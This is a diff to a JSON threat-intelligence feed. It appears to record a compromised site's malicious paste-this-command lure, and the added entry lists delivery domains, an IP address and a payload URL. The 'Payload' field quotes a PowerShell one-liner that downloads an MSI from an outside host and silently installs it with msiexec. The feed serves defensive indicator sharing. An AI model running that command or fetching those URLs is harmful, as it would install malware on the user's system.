@@ -1,5 +1,30 @@
 [
   {
+    "UrlDomain": "siebercomputerconsulting.com",
+    "DeliveryUrl": [
+      "ter.megerebete.click",
+      "stratuopro.com"
+    ],
+    "PayloadUrl": [
+      "https://stratuopro.com/x"
+    ],
+    "IP": [
+      "198.12.238.33"
+    ],
+    "Related": [
+      {
+        "Value": "https://ter.megerebete.click/ngmn_fctwdxzxrr69jfjvf7rjkeirlglm",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://stratuopro[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://stratuopro.com/x"
+    ],
+    "ReportId": "cmxgw6lxv04400omlz0bn4amt",
+    "ScannedAt": "2026-12-10T01:42:21.871000+00:00"
+  },
+  {
     "UrlDomain": "jamibo.nl",
     "DeliveryUrl": [],
     "PayloadUrl": [
